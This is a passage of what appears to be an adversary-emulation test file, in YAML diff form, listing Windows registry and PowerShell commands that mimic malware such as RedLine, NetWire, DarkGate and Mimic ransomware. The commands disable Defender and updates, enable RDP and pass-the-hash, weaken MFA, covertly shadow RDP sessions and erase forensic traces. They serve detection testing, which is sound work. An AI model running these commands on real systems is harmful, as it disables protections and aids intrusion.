+    See how azorult malware abuses this technique- https://app.any.run/tasks/a6f2ffe2-e6e2-4396-ae2e-04ea0143f2d8/'
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\UX Configuration"
+    /v Notification_Suppress /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\UX Configuration"
+    /v Notification_Suppress /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Allow RDP Remote Assistance Feature
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to allow rdp remote assistance feature. This feature allow specific
+
+    user to rdp connect on the targeted machine.
+
+    See how azorult malware abuses this technique- https://app.any.run/tasks/a6f2ffe2-e6e2-4396-ae2e-04ea0143f2d8/'
+  command: 'reg add "HKLM\System\CurrentControlSet\Control\Terminal Server" /v fAllowToGetHelp
+    /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKLM\System\CurrentControlSet\Control\Terminal Server" /v
+    fAllowToGetHelp /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: NetWire RAT Registry Key Creation
+  description: 'NetWire continues to create its home key (HKCU\SOFTWARE\NetWire) as
+    well as adding it into the auto-run group in the victim’s registry.
+
+    See how NetWire malware - https://app.any.run/tasks/41ecdbde-4997-4301-a350-0270448b4c8f/'
+  command: 'reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v NetWire
+    /t REG_SZ  /d "C:\Users\admin\AppData\Roaming\Install\Host.exe" /f
+
+    reg add HKCU\SOFTWARE\NetWire /v HostId /t REG_SZ /d HostId-kai6Ci /f
+
+    reg add HKCU\SOFTWARE\NetWire /v "Install Date" /t REG_SZ /d "2021-08-30 07:17:27"
+    /f
+
+    '
+  cleanup: 'reg delete HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v NetWire
+    /f >nul 2>&1
+
+    reg delete HKCU\SOFTWARE\NetWire /va /f >nul 2>&1
+
+    reg delete HKCU\SOFTWARE\NetWire /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Ursnif Malware Registry Key Creation
+  description: 'Ursnif downloads additional modules from the C&C server and saves
+    these in the registry folder HKEY_CURRENT_USER\Software\AppDataLow\Software\Microsoft\
+
+    More information - https://blog.trendmicro.com/trendlabs-security-intelligence/phishing-campaign-uses-hijacked-emails-to-deliver-ursnif-by-replying-to-ongoing-threads/'
+  command: 'reg add HKCU\Software\AppDataLow\Software\Microsoft\3A861D62-51E0-15700F2219A4
+    /v comsxRes /t REG_BINARY  /d 72656463616e617279 /f
+
+    '
+  cleanup: 'reg delete HKCU\Software\AppDataLow\Software\Microsoft\3A861D62-51E0-15700F2219A4
+    /va /f >nul 2>&1
+
+    reg delete HKCU\Software\AppDataLow\Software\Microsoft\3A861D62-51E0-15700F2219A4
+    /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Terminal Server Client Connection History Cleared
+  description: The built-in Windows Remote Desktop Connection (RDP) client (mstsc.exe)
+    saves the remote computer name (or IP address) and the username that is used to
+    login after each successful connection to the remote computer
+  command: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Terminal Server Client\Default"
+    /va /f
+
+    reg delete "HKEY_CURRENT_USER\Software\Microsoft\Terminal Server Client\Servers"
+    /f
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Disable Windows Error Reporting Settings
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to disable windows error reporting settings. This Windows feature\
+    \ allow the use to report bug, errors, failure or problems \nencounter in specific\
+    \ application or process.\nSee how azorult malware abuses this technique- https://app.any.run/tasks/a6f2ffe2-e6e2-4396-ae2e-04ea0143f2d8/"
+  command: 'reg add HKLM64\SOFTWARE\Policies\Microsoft\Windows Defender\Reporting
+    /v DisableEnhancedNotifications /t REG_DWORD /d 1 /f
+
+    reg add HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Reporting /v DisableEnhancedNotifications
+    /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete HKLM64\SOFTWARE\Policies\Microsoft\Windows Defender\Reporting
+    /v DisableEnhancedNotifications /f >nul 2>&1
+
+    reg delete HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Reporting /v DisableEnhancedNotifications
+    /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: DisallowRun Execution Of Certain Applications
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to prevent user running specific computer programs that could\
+    \ aid them in manually removing malware or detecting it \nusing security product."
+  command: 'reg add HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer
+    /v DisallowRun /t REG_DWORD /d 1 /f
+
+    reg add HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\DisallowRun
+    /f /t REG_SZ /v art1 /d "regedit.exe"
+
+    reg add HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\DisallowRun
+    /f /t REG_SZ /v art2 /d "cmd.exe"
+
+    '
+  cleanup: 'reg delete HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer
+    /v DisallowRun /f >nul 2>&1
+
+    reg delete HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\DisallowRun
+    /v art1 /f >nul 2>&1
+
+    reg delete HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\DisallowRun
+    /v art2 /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Enabling Restricted Admin Mode via Command_Prompt
+  description: 'Enabling Restricted Admin Mode via Command_Prompt,enables an attacker
+    to perform a pass-the-hash attack using RDP.
+
+
+    See [Passing the Hash with Remote Desktop](https://www.kali.org/blog/passing-hash-remote-desktop/)'
+  command: 'reg add "hklm\system\currentcontrolset\control\lsa" /f /v DisableRestrictedAdmin
+    /t REG_DWORD /d 0
+
+    '
+  cleanup: 'reg delete "hklm\system\currentcontrolset\control\lsa" /f /v DisableRestrictedAdmin
+    >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Mimic Ransomware - Enable Multiple User Sessions
+  description: "This test emulates Mimic ransomware's ability to enable multiple user\
+    \ sessions by modifying the AllowMultipleTSSessions value within the Winlogon\
+    \ registry key. \nSee [Mimic Ransomware Overview] (https://www.trendmicro.com/en_us/research/23/a/new-mimic-ransomware-abuses-everything-apis-for-its-encryption-p.html)"
+  command: 'reg add HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Winlogon
+    /t REG_DWORD /v AllowMultipleTSSessions /d 1 /f
+
+    '
+  cleanup: 'reg delete HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Winlogon
+    /v AllowMultipleTSSessions /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Mimic Ransomware - Allow Multiple RDP Sessions per User
+  description: "This test emulates Mimic ransomware's ability to enable multiple RDP\
+    \ sessions per user by modifying the fSingleSessionPerUser value within the Terminal\
+    \ Server registry key. \nSee [Mimic Ransomware Overview] (https://www.trendmicro.com/en_us/research/23/a/new-mimic-ransomware-abuses-everything-apis-for-its-encryption-p.html)"
+  command: 'reg add "HKLM\System\CurrentControlSet\Control\Terminal Server" /v fSingleSessionPerUser
+    /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg delete "HKLM\System\CurrentControlSet\Control\Terminal Server" /v
+    fSingleSessionPerUser /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Event Viewer Registry Modification - Redirection URL
+  description: Modify event viewer registry values to alter the behavior of the online
+    help redirection. Upon opening an event in event viewer and attempting to view
+    the help page for the event, it will open the URL or execute the program defined
+    in the redirection URL registry entry.
+  command: reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Event Viewer"
+    /v MicrosoftRedirectionURL /t REG_SZ /d "#{redirection_url}" /f
+  cleanup: reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Event Viewer"
+    /v MicrosoftRedirectionURL /t REG_SZ /d "http://go.microsoft.com/fwlink/events.asp"
+    /f
+  input_arguments:
+    redirection_url:
+      description: URL to open or file URI to execute upon opening the event help
+      type: url
+      default: file://C:\windows\system32\notepad.exe
+- name: Event Viewer Registry Modification - Redirection Program
+  description: Modify event viewer registry values to alter the behavior of the online
+    help redirection. Upon opening an event in event viewer and attempting to view
+    the help page for the event, it will execute the program defined in the redirection
+    program registry entry.
+  command: reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Event Viewer"
+    /v MicrosoftRedirectionProgram /t REG_EXPAND_SZ /d "#{redirection_program}" /f
+  cleanup: reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Event Viewer"
+    /v MicrosoftRedirectionProgram /t REG_EXPAND_SZ /f
+  input_arguments:
+    redirection_program:
+      description: Path of the program to execute upon opening the event help
+      type: path
+      default: C:\windows\system32\notepad.exe
+- name: Enabling Remote Desktop Protocol via Remote Registry
+  description: Enabling RDP through remote registry.
+  command: 'reg add "hklm\SYSTEM\CurrentControlSet\Control\Terminal Server\Winstations\RDP-Tcp"
+    /v SecurityLayer /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg add "hklm\SYSTEM\CurrentControlSet\Control\Terminal Server\Winstations\RDP-Tcp"
+    /v SecurityLayer /t REG_DWORD /d 2 /f
+
+    '
+  input_arguments: {}
+- name: Disable Win Defender Notification
+  description: Disable Win Defender Notification. Redline is using this to disable
+    this win defender feature.
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender Security Center\Notifications"
+    /v "DisableNotifications" /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender Security Center\Notifications"
+    /v "DisableNotifications" /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Disable Windows OS Auto Update
+  description: Disable Auto Update Windows OS feature. Redline is using this as part
+    of its defense evasion.
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate\AU" /v
+    "NoAutoUpdate" /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate\AU" /v
+    "NoAutoUpdate" /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Disable Windows Auto Reboot for current logon user
+  description: Disable Windows Auto Reboot for current logon user. Redline is using
+    this as part of its defense evasion.
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate\AU" /v
+    "NoAutoRebootWithLoggedOnUsers" /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate\AU" /v
+    "NoAutoRebootWithLoggedOnUsers" /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Windows Auto Update Option to Notify before download
+  description: Windows Auto Update Option to Notify before download. Redline is using
+    this as part of its defense evasion.
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate\AU" /v
+    "AUOptions" /t REG_DWORD /d 2 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate\AU" /v
+    "AUOptions" /t REG_DWORD /d 3 /f
+
+    '
+  input_arguments: {}
+- name: Do Not Connect To Win Update
+  description: Do Not Connect To Win Update. Redline is using this as part of its
+    defense evasion.
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate" /v "DoNotConnectToWindowsUpdateInternetLocations"
+    /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate" /v "DoNotConnectToWindowsUpdateInternetLocations"
+    /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Tamper Win Defender Protection
+  description: "Tamper Win Defender Protection. RedLine Stealer is executing another\
+    \ component file to modify this win defender feature in registry. \nTake note\
+    \ that this modification might not be enough to disable this feature but can be\
+    \ a good indicator of malicious process that \ntries to tamper this Win Defender\
+    \ feature settings."
+  command: 'reg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Features" /v "TamperProtection"
+    /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Features" /v "TamperProtection"
+    /t REG_DWORD /d 5 /f
+
+    '
+  input_arguments: {}
+- name: Snake Malware Registry Blob
+  description: 'The following native Test creates a registry blob in HKLM:\SOFTWARE\Classes\.wav\OpenWithProgIds,
+    which is related to Snake Malware. Per the report, upon execution, Snake''s WerFault.exe
+    will attempt to decrypt an encrypted blob within the Windows
+
+    registry that is typically found at HKLM:\SOFTWARE\Classes\.wav\OpenWithProgIds.
+    The encrypted data includes the AES key, IV, and path that is used to find and
+    decrypt the file containing Snake''s kernel driver and kernel driver loader.'
+  command: '$typicalPath = "HKLM:\SOFTWARE\Classes\.wav\OpenWithProgIds"; $randomBytes
+    = New-Object Byte[] 0x1000; (New-Object Random).NextBytes($randomBytes); New-ItemProperty
+    -Path $typicalPath -Name "AtomicSnake" -Value $randomBytes -PropertyType Binary
+    -Force | Out-Null
+
+    '
+  cleanup: '$typicalPath = "HKLM:\SOFTWARE\Classes\.wav\OpenWithProgIds"; Remove-ItemProperty
+    -Path $typicalPath -Name "AtomicSnake" -ErrorAction SilentlyContinue | Out-Null
+
+    '
+  input_arguments: {}
+- name: Allow Simultaneous Download Registry
+  description: A registry modification to allow Simultaneous download in the system.
+  command: 'reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
+    /v "MaxConnectionsPerServer" /t REG_DWORD /d 10 /f
+
+    reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings" /v
+    "MaxConnectionsPer1_0Server" /t REG_DWORD /d 10 /f
+
+    '
+  cleanup: 'reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
+    /v "MaxConnectionsPerServer" /f
+
+    reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
+    /v "MaxConnectionsPer1_0Server" /f
+
+    '
+  input_arguments: {}
+- name: Modify Internet Zone Protocol Defaults in Current User Registry - cmd
+  description: 'This test simulates an adversary modifying the Internet Zone Protocol
+    Defaults in the registry of the currently logged-in user using the reg.exe utility
+    via the command prompt. Such modifications can be indicative of an adversary trying
+    to weaken browser security settings. Upon execution, if successful, the message
+    "The operation completed successfully." will be displayed.
+
+    To verify the effects of the test:
+
+    1. Open the Registry Editor (regedit.exe).
+
+    2. Navigate to "HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults".
+
+    3. Check for the presence of the "http" and "https" DWORD values set to `0`.
+
+    Or run:
+
+    ```batch
+
+    reg query "HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults"
+
+    ```'
+  command: 'reg add "HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults" /v http /t REG_DWORD /d 0 /F
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults" /v https /t REG_DWORD /d 0 /F
+
+    '
+  cleanup: 'reg add "HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults" /v http /t REG_DWORD /d 3 /F
+
+    reg add "HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults" /v https /t REG_DWORD /d 3 /F
+
+    '
+  input_arguments: {}
+- name: Modify Internet Zone Protocol Defaults in Current User Registry - PowerShell
+  description: "This test simulates an adversary modifying the Internet Zone Protocol\
+    \ Defaults in the registry of the currently logged-in user using PowerShell. Such\
+    \ modifications can be indicative of an adversary attempting to weaken browser\
+    \ security settings. \nTo verify the effects of the test:\n1. Open the Registry\
+    \ Editor (regedit.exe).\n2. Navigate to \"HKEY_CURRENT_USER\\SOFTWARE\\Microsoft\\\
+    Windows\\CurrentVersion\\Internet Settings\\ZoneMap\\ProtocolDefaults\".\n3. Check\
+    \ for the presence of the \"http\" and \"https\" DWORD values set to `0`.\nOr\
+    \ run:\n```powershell\nGet-ItemProperty -Path 'HKCU:\\SOFTWARE\\Microsoft\\Windows\\\
+    CurrentVersion\\Internet Settings\\ZoneMap\\ProtocolDefaults' | Select-Object\
+    \ http,https\n```"
+  command: '# Set the registry values for http and https to 0
+
+    Set-ItemProperty -Path ''HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults'' -Name ''http'' -Value 0
+
+    Set-ItemProperty -Path ''HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults'' -Name ''https'' -Value 0
+
+    '
+  cleanup: '# Restore the registry values for http and https to 3
+
+    Set-ItemProperty -Path ''HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults'' -Name ''http'' -Value 3
+
+    Set-ItemProperty -Path ''HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\ProtocolDefaults'' -Name ''https'' -Value 3
+
+    '
+  input_arguments: {}
+- name: Activities To Disable Secondary Authentication Detected By Modified Registry
+    Value.
+  description: 'Detect the disable secondary authentication activities that adversary
+    attempt to bypass MFA and to get the unauthorized access to the system or sensitive
+    data.
+
+    See the related article (https://admx.help/?Category=Windows_10_2016&Policy=Microsoft.Policies.SecondaryAuthenticationFactor::MSSecondaryAuthFactor_AllowSecondaryAuthenticationDevice).'
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\SecondaryAuthenticationFactor"
+    /v "AllowSecondaryAuthenticationDevice" /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\SecondaryAuthenticationFactor"
+    /v "AllowSecondaryAuthenticationDevice" /t REG_DWORD /d 1 /f
+
+    '
+  input_arguments: {}
+- name: Activities To Disable Microsoft [FIDO Aka Fast IDentity Online] Authentication
+    Detected By Modified Registry Value.
+  description: 'Detect the Microsoft FIDO authentication disable activities that adversary
+    attempt to gains access to login credentials (e.g., passwords), they may be able
+    to impersonate the user and access sensitive accounts or data and also increases
+    the risk of falling victim to phishing attacks.
+
+    See the related article (https://admx.help/?Category=Windows_10_2016&Policy=Microsoft.Policies.FidoAuthentication::AllowFidoDeviceSignon).'
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FIDO" /v "AllowExternalDeviceSignon"
+    /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FIDO" /v "AllowExternalDeviceSignon"
+    /t REG_DWORD /d 1 /f
+
+    '
+  input_arguments: {}
+- name: Scarab Ransomware Defense Evasion Activities
+  description: 'Scarab Ransomware defense evasion activities that can abuse the registry
+    values to modify the settings of the Credential Security Support Provider to overcome
+    potential RDP connection issues.
+
+    [Scarab Ransomware Article](https://www.welivesecurity.com/en/eset-research/scarabs-colon-izing-vulnerable-servers/)'
+  command: 'reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\CredSSP\Parameters"
+    /v AllowEncryptionOracle /t REG_DWORD /d 2 /f
+
+    '
+  cleanup: 'reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\CredSSP\Parameters"
+    /v AllowEncryptionOracle /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Disable Remote Desktop Anti-Alias Setting Through Registry
+  description: A modification registry to disable RDP anti-alias settings. This technique
+    was seen in DarkGate malware as part of its installation
+  command: 'reg add "HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows NT\Terminal
+    Services" /v "DisableRemoteDesktopAntiAlias" /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add "HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows NT\Terminal
+    Services" /v "DisableRemoteDesktopAntiAlias" /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Disable Remote Desktop Security Settings Through Registry
+  description: A modification registry to disable RDP security settings. This technique
+    was seen in DarkGate malware as part of its installation
+  command: 'reg add "HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows NT\Terminal
+    Services" /v "DisableSecuritySettings" /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add "HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows NT\Terminal
+    Services" /v "DisableSecuritySettings" /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Disabling ShowUI Settings of Windows Error Reporting (WER)
+  description: "A modification registry to disable ShowUI settings of Windows Error\
+    \ Report. This registry setting can influence the behavior of error reporting\
+    \ dialogs or prompt box. \nThis technique was seen in DarkGate malware as part\
+    \ of its installation."
+  command: 'reg add "HKCU\Software\Microsoft\Windows\Windows Error Reporting" /v DontShowUI
+    /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add "HKCU\Software\Microsoft\Windows\Windows Error Reporting" /v DontShowUI
+    /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Enable Proxy Settings
+  description: A modification registry to enable proxy settings. This technique was
+    seen in DarkGate malware as part of its installation.
+  command: 'reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
+    /v ProxyEnable /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
+    /v ProxyEnable /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Set-Up Proxy Server
+  description: A modification registry to setup proxy server. This technique was seen
+    in DarkGate malware as part of its installation.
+  command: 'reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
+    /v ProxyServer /t REG_SZ /d "proxy.atomic-test.com:8080" /f
+
+    '
+  cleanup: 'reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
+    /v ProxyServer /f
+
+    '
+  input_arguments: {}
+- name: RDP Authentication Level Override
+  description: A modification registry to override RDP Authentication Level. This
+    technique was seen in DarkGate malware as part of its installation.
+  command: 'reg add "HKCU\Software\Microsoft\Terminal Server Client" /v AuthenticationLevelOverride
+    /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg delete "HKCU\Software\Microsoft\Terminal Server Client" /v AuthenticationLevelOverride
+
+    '
+  input_arguments: {}
+- name: Enable RDP via Registry (fDenyTSConnections)
+  description: "Modify the registry value of fDenyTSConnections to allow incoming\
+    \ RDP connections. \nThis activity has been observed by multiple ransomware groups,\
+    \ including Hive ransomware. \n[Reference](https://www.rapid7.com/blog/post/2023/01/11/increasing-the-sting-of-hive-ransomware/)"
+  command: reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections
+    /t REG_DWORD /d 0 /f
+  cleanup: 'if #{remove_rdp_access_during_cleanup} EQU 1 (reg delete "HKLM\SYSTEM\CurrentControlSet\Control\Terminal
+    Server" /v fDenyTSConnections /f >nul 2>&1)'
+  input_arguments:
+    remove_rdp_access_during_cleanup:
+      description: Set to 1 if you want the cleanup to remove RDP access to machine
+      type: integer
+      default: '0'
+- name: Disable Windows Prefetch Through Registry
+  description: Modify the registry of the machine to disable prefetch. Disabling prefetch
+    will remove one artifact for evidence of application execution. Restart is required
+    post modification
+  command: 'reg add "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory
+    Management\PrefetchParameters" /v "EnablePrefetcher" /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg add "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory
+    Management\PrefetchParameters" /v "EnablePrefetcher" /t REG_DWORD /d 3 /f
+
+    '
+  input_arguments: {}
+- name: Setting Shadow key in Registry for RDP Shadowing
+  description: 'Microsoft Remote Desktop Protocol (RDP) supports a “shadowing” feature
+    and RDP is available in all Windows Server Operating Systems and the business
+    editions of end-user Windows versions.
+
+    In order to use the RDP shadowing feature, the Remote Desktop Services (TermService)
+    service needs to be running (which it does by default), a rule needs to be enabled
+    in the Windows Firewall and in case of stealth reasons, a setting needs to be
+    configured to not prompt the user for permission when they are being shadowed.
+
+    In order to configure RDP shadowing session in a quiet mode.  The registry of
+    a remote system can be updated using several protocols, depending on the accessible
+    ports and configuration of the services listening on those ports. Our aim is to
+    set the Shadow value in HKLM\Software\Policies\Microsoft\Windows NT\Terminal Services
+    on the remote machine to 2, which allows us to both view and control the session
+    without the user being informed.
+
+    [Reference](https://blog.bitsadmin.com/spying-on-users-using-rdp-shadowing)'
+  command: '$s= New-CimSession -Computername #{server_name} -SessionOption (New-CimSessionOption
+    -Protocol Dcom)
+
+    Get-CimInstance -Namespace ROOT\StandardCimv2 -ClassName MSFT_NetFirewallRule
+    -Filter ''DisplayName="Remote Desktop - Shadow (TCP-In)"'' -CimSession $s | Invoke-CimMethod
+    -MethodName Enable
+
+    Invoke-CimMethod -ClassName StdRegProv -MethodName SetDWORDValue -Arguments @{hDefKey=[uint32]2147483650;
+    sSubKeyName="Software\Policies\Microsoft\Windows NT\Terminal Services"; sValueName="shadow";
+    uValue=[uint32]2} -CimSession $s'
+  cleanup: 'Invoke-CimMethod -ClassName StdRegProv -MethodName DeleteValue -Arguments
+    @{hDefKey=[uint32]2147483650; sSubKeyName="Software\Policies\Microsoft\Windows
+    NT\Terminal Services"; sValueName="Shadow"} -CimSession $s
+
+    '
+  input_arguments:
+    server_name:
+      description: The remote server that we need to shadow and have to do the registry
+        modification.
+      type: string
+      default: localhost
+- name: Flush Shimcache
+  description: 'The ShimCache is a component in Windows operating systems that stores
+    information about recently executed applications. It is used by the operating
+    system to speed up the launching process of applications. The ShimCache is also
+    used by IR teams and Forensic teams. Forensic investigators can use the ShimCache
+    to determine which programs have been executed on a system, even if they have
+    been deleted or their logs have been cleared.Reference : https://blueteamops.medium.com/shimcache-flush-89daff28d15e'
+  command: Rundll32.exe apphelp.dll,ShimFlushCache
+  cleanup: ''
+  input_arguments: {}
+- name: Disable Windows Remote Desktop Protocol
+  description: Modify the registry of the machine to disable remote desktop protocol.
+  command: 'reg add "HKLM\System\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections
+    /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKLM\System\CurrentControlSet\Control\Terminal Server" /v
+    fDenyTSConnections /f
+
+    '
+  input_arguments: {}
+- name: Enforce Smart Card Authentication Through Registry
+  description: Enforce Smart Card Authentication Through Registry
+  command: 'reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v scforceoption /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v scforceoption /f
+
+    '
+  input_arguments: {}
+- name: Requires the BitLocker PIN for Pre-boot authentication
+  description: Requires the BitLocker PIN for Pre-boot authentication
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UseAdvancedStartup /t
+    REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UseAdvancedStartup
+    /f
+
+    '
+  input_arguments: {}
+- name: Modify EnableBDEWithNoTPM Registry entry
+  description: Allow BitLocker without a compatible TPM (requires a password)
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v EnableBDEWithNoTPM /t
+    REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete ""HKLM\SOFTWARE\Policies\Microsoft\FVE"" /v EnableBDEWithNoTPM
+    /f
+
+    '
+  input_arguments: {}
+- name: Modify UseTPM Registry entry
+  description: Use Trusted Platform Module (TPM) for Bitlocker tool
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UseTPM /t REG_DWORD
+    /d 2 /f
+
+    '
+  cleanup: 'reg delete ""HKLM\SOFTWARE\Policies\Microsoft\FVE"" /v UseTPM /f
+
+    '
+  input_arguments: {}
+- name: Modify UseTPMPIN Registry entry
+  description: Allow startup PIN with TPM for Bitlocker tool
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UseTPMPIN /t REG_DWORD
+    /d 2 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UseTPMPIN /f
+
+    '
+  input_arguments: {}
+- name: Modify UseTPMKey Registry entry
+  description: Allow startup key with TPM for Bitlocker tool
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UseTPMKey /t REG_DWORD
+    /d 2 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UseTPMKey /f
+
+    '
+  input_arguments: {}
+- name: Modify UseTPMKeyPIN Registry entry
+  description: Allow startup key and PIN with TPM for Bitlocker tool
+  command: 'reg add "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UseTPMKeyPIN /t REG_DWORD
+    /d 2 /f
+
+    '
+  cleanup: 'reg delete "HKLM\SOFTWARE\Policies\Microsoft\FVE" /v UseTPMKeyPIN /f
+
+    '
+  input_arguments: {}
+- name: Modify EnableNonTPM Registry entry
+  description: Allow Bitlocker without TPM for Bitlocker tool
